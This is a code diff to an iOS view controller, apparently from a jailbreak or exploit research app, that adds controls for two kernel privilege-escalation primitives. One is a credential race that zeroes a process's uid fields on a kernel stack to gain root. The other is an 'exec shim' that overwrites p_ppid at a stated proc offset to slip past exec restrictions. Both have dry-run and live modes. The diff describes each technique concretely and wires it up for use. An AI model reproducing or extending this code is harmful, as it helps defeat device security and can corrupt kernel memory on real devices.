@@ -8,6 +8,8 @@
 #import "../Exploits/terminus/rc/demo_target.h"
 #import "../Exploits/terminus/rc/remotecall/duo_milestone.h"
 #import "../Exploits/terminus/rc/remotecall/duo_worker_io.h"
+#import "../Exploits/terminus/rc/cred_race/duo_cred_race.h"
+#import "../Exploits/terminus/rc/cred_race/duo_ppid_shim.h"
 
 #import <dlfcn.h>
 #import <mach-o/loader.h>
@@ -40,6 +42,12 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
 @property (nonatomic, strong) UIButton *rcOverlayButton;
 @property (nonatomic, strong) UIButton *fiveIconButton;
 @property (nonatomic, strong) UIButton *snowButton;
+@property (nonatomic, strong) UIButton *rootDryButton;
+@property (nonatomic, strong) UIButton *rootLiveButton;
+@property (nonatomic, strong) UITextField *shimPathField;
+@property (nonatomic, strong) UIButton *shimDryButton;
+@property (nonatomic, strong) UIButton *shimControlButton;
+@property (nonatomic, strong) UIButton *shimLiveButton;
 @property (nonatomic, strong) UITextView *logView;
 
 @property (nonatomic) dispatch_queue_t workerQueue;
@@ -55,7 +63,9 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
 @property (nonatomic) BOOL operationInFlight;
 @property (nonatomic) BOOL autorunMode;
 @property (nonatomic) BOOL autorunRC;
+@property (nonatomic) BOOL autorunRootDry;
 @property (nonatomic) BOOL autorunStarted;
+@property (nonatomic) BOOL rootDryrunPassed;
 @property (nonatomic) int lastDeinitStatus;
 
 @end
@@ -310,6 +320,51 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
     self.snowButton = snowButton;
     [stack addArrangedSubview:snowButton];
 
+    UILabel *rootHeadline = [self makeValueLabelWithFont:[UIFont systemFontOfSize:15 weight:UIFontWeightSemibold] color:[UIColor labelColor]];
+    rootHeadline.text = @"Root with kernel R/W only (no code execution in the kernel)";
+    [stack addArrangedSubview:rootHeadline];
+
+    UILabel *rootNote = [self makeValueLabelWithFont:[UIFont systemFontOfSize:12.5 weight:UIFontWeightRegular] color:[UIColor secondaryLabelColor]];
+    rootNote.text = @"• Cred race: a worker thread loops setgroups(); a writer zeroes cr_uid/cr_ruid of the credential model the kernel builds on the worker's "
+                     "kernel stack, so the kernel installs a uid 0 credential itself. Dry-run only reads.\n"
+                     "• Exec shim: fork, hold the child, set its p_ppid (proc+0x20) to 1, exec. Lets a non-platform parent exec a non-platform binary (depth one).";
+    [stack addArrangedSubview:rootNote];
+
+    UIStackView *rootStack = [[UIStackView alloc] init];
+    rootStack.axis = UILayoutConstraintAxisHorizontal;
+    rootStack.spacing = 12;
+    rootStack.distribution = UIStackViewDistributionFillEqually;
+    self.rootDryButton = [self makeActionButton:@"Cred race: dry-run" color:[UIColor systemOrangeColor] action:@selector(rootDryTapped)];
+    self.rootLiveButton = [self makeActionButton:@"Cred race: LIVE (kernel writes)" color:[UIColor systemRedColor] action:@selector(rootLiveTapped)];
+    [rootStack addArrangedSubview:self.rootDryButton];
+    [rootStack addArrangedSubview:self.rootLiveButton];
+    [stack addArrangedSubview:rootStack];
+
+    self.shimPathField = [[UITextField alloc] init];
+    self.shimPathField.text = @"/var/jb/usr/bin/true";
+    self.shimPathField.placeholder = @"path of the binary the shim child execs";
+    self.shimPathField.borderStyle = UITextBorderStyleRoundedRect;
+    self.shimPathField.font = [UIFont monospacedSystemFontOfSize:13 weight:UIFontWeightRegular];
+    self.shimPathField.autocorrectionType = UITextAutocorrectionTypeNo;
+    self.shimPathField.autocapitalizationType = UITextAutocapitalizationTypeNone;
+    self.shimPathField.keyboardType = UIKeyboardTypeURL;
+    self.shimPathField.returnKeyType = UIReturnKeyDone;
+    [self.shimPathField addTarget:self action:@selector(shimPathFieldDone) forControlEvents:UIControlEventEditingDidEndOnExit];
+    [self.shimPathField.heightAnchor constraintEqualToConstant:36].active = YES;
+    [stack addArrangedSubview:self.shimPathField];
+
+    UIStackView *shimStack = [[UIStackView alloc] init];
+    shimStack.axis = UILayoutConstraintAxisHorizontal;
+    shimStack.spacing = 12;
+    shimStack.distribution = UIStackViewDistributionFillEqually;
+    self.shimDryButton = [self makeActionButton:@"Shim: dry-run" color:[UIColor systemOrangeColor] action:@selector(shimDryTapped)];
+    self.shimControlButton = [self makeActionButton:@"Shim: control" color:[UIColor systemGrayColor] action:@selector(shimControlTapped)];
+    self.shimLiveButton = [self makeActionButton:@"Shim: LIVE (1 kwrite)" color:[UIColor systemRedColor] action:@selector(shimLiveTapped)];
+    [shimStack addArrangedSubview:self.shimDryButton];
+    [shimStack addArrangedSubview:self.shimControlButton];
+    [shimStack addArrangedSubview:self.shimLiveButton];
+    [stack addArrangedSubview:shimStack];
+
     self.logView = [[UITextView alloc] init];
     self.logView.editable = NO;
     self.logView.font = [UIFont monospacedSystemFontOfSize:11.5 weight:UIFontWeightRegular];
@@ -332,6 +387,22 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
     }
 }
 
+- (UIButton *)makeActionButton:(NSString *)title color:(UIColor *)color action:(SEL)action
+{
+    UIButton *button = [UIButton buttonWithType:UIButtonTypeSystem];
+    [button setTitle:title forState:UIControlStateNormal];
+    [button setTitleColor:[UIColor whiteColor] forState:UIControlStateNormal];
+    [button setTitleColor:[UIColor colorWithWhite:1 alpha:0.5] forState:UIControlStateDisabled];
+    button.backgroundColor = color;
+    button.titleLabel.font = [UIFont systemFontOfSize:13 weight:UIFontWeightSemibold];
+    button.titleLabel.adjustsFontSizeToFitWidth = YES;
+    button.titleLabel.minimumFontSize = 10;
+    button.layer.cornerRadius = 10;
+    [button.heightAnchor constraintEqualToConstant:44].active = YES;
+    [button addTarget:self action:action forControlEvents:UIControlEventTouchUpInside];
+    return button;
+}
+
 - (void)updateButtonsForBusy:(BOOL)busy ready:(BOOL)ready
 {
     self.startButton.enabled = !busy && !ready && [self functionsAvailable];
@@ -340,6 +411,16 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
     self.rcOverlayButton.enabled = self.rcPIDButton.enabled;
     self.fiveIconButton.enabled = self.rcPIDButton.enabled;
     self.snowButton.enabled = self.rcPIDButton.enabled;
+    self.rootDryButton.enabled = self.rcPIDButton.enabled;
+    self.rootLiveButton.enabled = self.rcPIDButton.enabled;
+    self.shimDryButton.enabled = self.rcPIDButton.enabled;
+    self.shimControlButton.enabled = self.rcPIDButton.enabled;
+    self.shimLiveButton.enabled = self.rcPIDButton.enabled;
+}
+
+- (void)shimPathFieldDone
+{
+    [self.shimPathField resignFirstResponder];
 }
 
 - (void)appendLog:(NSString *)line
@@ -487,6 +568,34 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
                             });
                         }];
                     }];
+                } else if (self.autorunRootDry) {
+                    // Headless check of both root primitives without any kernel write:
+                    // cred-race dry-run, then the exec shim dry-run (child never execs).
+                    [self appendLog:@"[autorun] KRW ready; running root dry-runs"];
+                    KRWDuoCredRacePlan plan;
+                    memset(&plan, 0, sizeof(plan));
+                    NSError *raceError = nil;
+                    BOOL raceOK = krw_duo_cred_race_dryrun(^(NSString *line) {
+                        [self appendLog:line];
+                    }, &plan, &raceError);
+                    [self appendLog:[NSString stringWithFormat:@"[autorun] cred race dry-run=%d %@", raceOK ? 1 : 0,
+                                     raceError ? raceError.localizedDescription : @""]];
+                    KRWDuoPpidShimReport shim;
+                    memset(&shim, 0, sizeof(shim));
+                    NSError *shimError = nil;
+                    BOOL shimOK = krw_duo_ppid_shim(KRWDuoPpidShimDryRun, "/var/jb/usr/bin/true", NULL, NULL, 5000,
+                                                    ^(NSString *line) { [self appendLog:line]; }, &shim, &shimError);
+                    [self appendLog:[NSString stringWithFormat:@"[autorun] exec shim dry-run=%d %@", shimOK ? 1 : 0,
+                                     shimError ? shimError.localizedDescription : @""]];
+                    int dryCode = (magicOK && raceOK && shimOK) ? 0 : 6;
+                    [self stopKRWWithCompletion:^{
+                        int code = (self.lastDeinitStatus == 0) ? dryCode : 7;
+                        [self appendLog:[NSString stringWithFormat:@"[autorun] race=%d shim=%d deinit=%d exit=%d",
+                                         raceOK ? 1 : 0, shimOK ? 1 : 0, self.lastDeinitStatus, code]];
+                        dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(0.3 * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{
+                            exit(code);
+                        });
+                    }];
                 } else {
                     [self appendLog:[NSString stringWithFormat:@"[autorun] init done magicOK=%d; running krw_deinit", magicOK ? 1 : 0]];
                     [self stopKRWWithCompletion:^{
@@ -504,6 +613,7 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
 
 - (void)stopTapped
 {
+    krw_duo_cred_race_request_stop();
     [self stopKRWWithCompletion:nil];
 }
 
@@ -622,6 +732,196 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
     });
 }
 
+#pragma mark - Root primitives (kR/W only; sptm-research B7)
+
+- (BOOL)rootPrimitivePreconditions:(NSString **)error
+{
+    if (![self functionsAvailable]) {
+        if (error) *error = @"terminus.framework is not loaded";
+        return NO;
+    }
+    if (!self.krwIsReadyFn || !self.krwIsReadyFn()) {
+        if (error) *error = @"start KRW first";
+        return NO;
+    }
+    if (self.operationInFlight) {
+        if (error) *error = @"another operation is running";
+        return NO;
+    }
+    return YES;
+}
+
+- (void)finishRootOperation
+{
+    dispatch_async(dispatch_get_main_queue(), ^{
+        self.operationInFlight = NO;
+        [self updateButtonsForBusy:NO ready:(self.krwIsReadyFn && self.krwIsReadyFn())];
+    });
+}
+
+- (void)rootDryTapped
+{
+    NSString *problem = nil;
+    if (![self rootPrimitivePreconditions:&problem]) {
+        if (problem) [self appendLog:[NSString stringWithFormat:@"cred race dry-run: %@", problem]];
+        return;
+    }
+    self.operationInFlight = YES;
+    [self updateButtonsForBusy:YES ready:YES];
+    [self appendLog:@"=== Root: cred model race DRY-RUN (kernel reads only) ==="];
+    __weak typeof(self) weakSelf = self;
+    dispatch_async(self.workerQueue, ^{
+        __strong typeof(weakSelf) self = weakSelf;
+        if (!self) return;
+        KRWDuoCredRacePlan plan;
+        memset(&plan, 0, sizeof(plan));
+        NSError *error = nil;
+        BOOL ok = krw_duo_cred_race_dryrun(^(NSString *line) {
+            [self appendLog:line];
+        }, &plan, &error);
+        [self appendLog:[NSString stringWithFormat:@"cred race dry-run %@%@ %@", ok ? @"PASSED" : @"FAILED",
+                          ok ? [NSString stringWithFormat:@" (anchors %u, closure live %u/%u, write target 0x%016llx)",
+                                plan.anchorsChecked, plan.present, plan.samples, plan.writeAddress] : @"",
+                          error ? error.localizedDescription : @""]];
+        self.rootDryrunPassed = ok;
+        [self finishRootOperation];
+    });
+}
+
+- (void)rootLiveTapped
+{
+    NSString *problem = nil;
+    if (![self rootPrimitivePreconditions:&problem]) {
+        if (problem) [self appendLog:[NSString stringWithFormat:@"cred race LIVE: %@", problem]];
+        return;
+    }
+    if (!krw_duo_cred_race_has_valid_plan()) {
+        [self appendLog:@"cred race LIVE: run the dry-run first"];
+        return;
+    }
+    NSString *message = @"Until getuid() returns 0, a writer thread stores 8 zero bytes about every 5 µs at the "
+                         "credential model on the worker thread's kernel stack. The address was validated by the dry-run; "
+                         "a wrong address would corrupt kernel memory and can panic the device (it reboots). Stop & Restore ends the race.";
+    UIAlertController *alert = [UIAlertController alertControllerWithTitle:@"LIVE: write to a kernel stack"
+                                                                   message:message
+                                                            preferredStyle:UIAlertControllerStyleAlert];
+    [alert addAction:[UIAlertAction actionWithTitle:@"Cancel" style:UIAlertActionStyleCancel handler:nil]];
+    __weak typeof(self) weakSelf = self;
+    [alert addAction:[UIAlertAction actionWithTitle:@"Run LIVE race" style:UIAlertActionStyleDestructive
+                                            handler:^(UIAlertAction *action) {
+        [weakSelf runCredRaceLive];
+    }]];
+    [self presentViewController:alert animated:YES completion:nil];
+}
+
+- (void)runCredRaceLive
+{
+    if (self.operationInFlight) return;
+    self.operationInFlight = YES;
+    [self updateButtonsForBusy:YES ready:YES];
+    self.stopButton.enabled = YES;
+    [self appendLog:@"=== Root: cred model race LIVE (press Stop & Restore to abort) ==="];
+    __weak typeof(self) weakSelf = self;
+    dispatch_async(self.workerQueue, ^{
+        __strong typeof(weakSelf) self = weakSelf;
+        if (!self) return;
+        KRWDuoCredRaceResult result;
+        memset(&result, 0, sizeof(result));
+        NSError *error = nil;
+        BOOL ok = krw_duo_cred_race_live(15, 5000000, ^(NSString *line) {
+            [self appendLog:line];
+        }, &result, &error);
+        [self appendLog:[NSString stringWithFormat:@"cred race LIVE %@: %llu writes in %.3f s, getuid()=%u geteuid()=%u, kernel cr_uid=%u%@",
+                          ok ? @"WON" : @"not won", (unsigned long long)result.writes, result.seconds,
+                          result.uidAfter, result.euidAfter, result.kernelCrUid,
+                          (!ok && error) ? [NSString stringWithFormat:@" (%@)", error.localizedDescription] : @""]];
+        dispatch_async(dispatch_get_main_queue(), ^{
+            if (ok) {
+                self.statusLabel.text = @"Status: KRW ACTIVE · uid 0 ✓";
+            }
+            [self finishRootOperation];
+        });
+    });
+}
+
+- (void)runShimMode:(KRWDuoPpidShimMode)mode
+{
+    if (self.operationInFlight) return;
+    [self.shimPathField resignFirstResponder];
+    NSString *path = [self.shimPathField.text stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]];
+    if (path.length == 0) {
+        [self appendLog:@"shim: enter a binary path first"];
+        return;
+    }
+    self.operationInFlight = YES;
+    [self updateButtonsForBusy:YES ready:YES];
+    static NSString *const names[] = { @"DRY-RUN (no write, no exec)", @"CONTROL (exec without the write)", @"LIVE (1 kwrite + exec)" };
+    [self appendLog:[NSString stringWithFormat:@"=== Exec shim %@: %@ ===", names[mode], path]];
+    __weak typeof(self) weakSelf = self;
+    dispatch_async(self.workerQueue, ^{
+        __strong typeof(weakSelf) self = weakSelf;
+        if (!self) return;
+        KRWDuoPpidShimReport report;
+        memset(&report, 0, sizeof(report));
+        NSError *error = nil;
+        BOOL ok = krw_duo_ppid_shim(mode, path.fileSystemRepresentation, NULL, NULL, 5000, ^(NSString *line) {
+            [self appendLog:line];
+        }, &report, &error);
+        [self appendLog:[NSString stringWithFormat:@"shim %@: child %d, proc 0x%016llx, p_pid=%u p_ppid %u -> %u, %@, %@%@",
+                          ok ? @"done" : @"FAILED", report.childPid, report.childProc, report.pidSeen, report.ppidSeen,
+                          report.ppidAfter,
+                          report.execSucceeded ? @"exec OK" : (mode == KRWDuoPpidShimDryRun ? @"no exec (dry-run)" :
+                              [NSString stringWithFormat:@"exec errno %d", report.execErrno]),
+                          report.reaped ? [NSString stringWithFormat:@"exit %d", report.exitCode] : @"still running",
+                          (!ok && error) ? [NSString stringWithFormat:@" (%@)", error.localizedDescription] : @""]];
+        [self finishRootOperation];
+    });
+}
+
+- (void)shimDryTapped
+{
+    NSString *problem = nil;
+    if (![self rootPrimitivePreconditions:&problem]) {
+        if (problem) [self appendLog:[NSString stringWithFormat:@"shim dry-run: %@", problem]];
+        return;
+    }
+    [self runShimMode:KRWDuoPpidShimDryRun];
+}
+
+- (void)confirmShimMode:(KRWDuoPpidShimMode)mode
+{
+    NSString *problem = nil;
+    if (![self rootPrimitivePreconditions:&problem]) {
+        if (problem) [self appendLog:[NSString stringWithFormat:@"shim: %@", problem]];
+        return;
+    }
+    NSString *path = self.shimPathField.text ?: @"";
+    BOOL live = mode == KRWDuoPpidShimLive;
+    NSString *message = live ?
+        [NSString stringWithFormat:@"Forks a child, holds it, writes 1 into its p_ppid (proc+0x20) with one 4-byte kwrite, then execs:\n%@\nThe exec'd program reports getppid() == 1. The write is to the regular proc zone and is verified by read-back.", path] :
+        [NSString stringWithFormat:@"Forks a child and execs it WITHOUT the p_ppid write, to capture the baseline result for:\n%@", path];
+    UIAlertController *alert = [UIAlertController alertControllerWithTitle:live ? @"Shim LIVE: one kernel write, then exec" : @"Shim control: exec without the write"
+                                                                   message:message
+                                                            preferredStyle:UIAlertControllerStyleAlert];
+    [alert addAction:[UIAlertAction actionWithTitle:@"Cancel" style:UIAlertActionStyleCancel handler:nil]];
+    __weak typeof(self) weakSelf = self;
+    [alert addAction:[UIAlertAction actionWithTitle:live ? @"Write and exec" : @"Exec" style:UIAlertActionStyleDestructive
+                                            handler:^(UIAlertAction *action) {
+        [weakSelf runShimMode:mode];
+    }]];
+    [self presentViewController:alert animated:YES completion:nil];
+}
+
+- (void)shimControlTapped
+{
+    [self confirmShimMode:KRWDuoPpidShimControl];
+}
+
+- (void)shimLiveTapped
+{
+    [self confirmShimMode:KRWDuoPpidShimLive];
+}
+
 - (void)stopKRWWithCompletion:(dispatch_block_t _Nullable)completion
 {
     if (!self.krwDeinitFn) {
@@ -637,6 +937,7 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
     dispatch_async(self.workerQueue, ^{
         __strong typeof(weakSelf) self = weakSelf;
         int status = 0;
+        if (self) krw_duo_cred_race_stop();
         if (self && self.krwIsReadyFn && self.krwIsReadyFn()) {
             [self appendLog:@"=== Running krw_deinit (restoring kernel socket queue) ==="];
             status = self.krwDeinitFn();
@@ -662,7 +963,8 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
 {
     if (!self.krwIsReadyFn || !self.krwDeinitFn) return;
     dispatch_async(self.workerQueue, ^{
-        if (self.krwIsReadyFn() && self.krwDeinitFn) {
+        krw_duo_cred_race_stop();
+        if (self.krwIsReadyFn() && self.krwDeinitFn()) {
             int r = self.krwDeinitFn();
             NSLog(@"[TerminusKRW] background/exit krw_deinit -> %d", r);
         }
@@ -681,6 +983,7 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
     __weak typeof(self) weakSelf = self;
     dispatch_async(self.workerQueue, ^{
         __strong typeof(weakSelf) self = weakSelf;
+        if (self) krw_duo_cred_race_stop();
         if (self && self.krwIsReadyFn && self.krwDeinitFn && self.krwIsReadyFn()) {
             int r = self.krwDeinitFn();
             [self appendLog:[NSString stringWithFormat:@"App backgrounded -> automatic krw_deinit (%d)", r]];
@@ -703,6 +1006,7 @@ typedef NSString *(*DOTerminusLastErrorFn)(void);
 
 - (void)onWillTerminate
 {
+    krw_duo_cred_race_stop();
     if (self.krwIsReadyFn && self.krwDeinitFn && self.krwIsReadyFn()) {
         // Best-effort synchronous restore before exit
         self.krwDeinitFn();
